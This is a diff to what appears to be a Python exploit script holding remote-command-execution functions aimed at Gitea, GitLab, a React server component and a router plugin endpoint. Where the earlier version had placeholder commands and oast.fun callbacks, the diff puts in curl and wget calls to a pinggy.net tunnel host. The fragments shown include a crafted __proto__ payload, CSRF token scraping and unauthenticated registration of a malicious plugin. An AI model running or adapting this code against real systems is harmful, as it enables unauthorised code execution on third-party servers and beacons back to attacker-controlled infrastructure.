@@ -264,7 +264,7 @@ def split_output(raw: bytes) -> tuple[str, int | None]:
 def gitea_shell(target):
 
     username = "pocuser"
-    command = "cmd  aqui"
+    command = "curl  https://rjwfh-170-239-1-163.free.pinggy.net/giteia"
 
     if "\0" in command:
         raise PocError("command must not contain a NUL character")
@@ -365,7 +365,7 @@ def gitea_shell(target):
 
 ###################################################################################
 
-command = 'cmd  aqui'
+command = 'curl  https://rjwfh-170-239-1-163.free.pinggy.net/gitlab'
 
 session = requests.session()
 CSRF_PATTERN = re.compile(rb'csrf-token" content="(.*?)" />')
@@ -398,7 +398,7 @@ def gitlab_shell(url):
 
 def react_shell(url):
 
-    cmd = 'curl uxevjpdxgotuzieikljvgei3yamlmh3ym.oast.fun/react'
+    cmd = 'curl  https://rjwfh-170-239-1-163.free.pinggy.net/react'
     crafted_chunk = {
         "then": "$1:__proto__:then",
         "status": "resolved_model",
@@ -436,7 +436,7 @@ def react_shell(url):
 #######################################################################
 
 
-def router_shell(url, cmd="wget uxevjpdxgotuzieikljvgei3yamlmh3ym.oast.fun/"):
+def router_shell(url, cmd="wget   https://rjwfh-170-239-1-163.free.pinggy.net/router"):
     url = url.rstrip("/")
 
     # 1) Register malicious custom plugin (no auth)
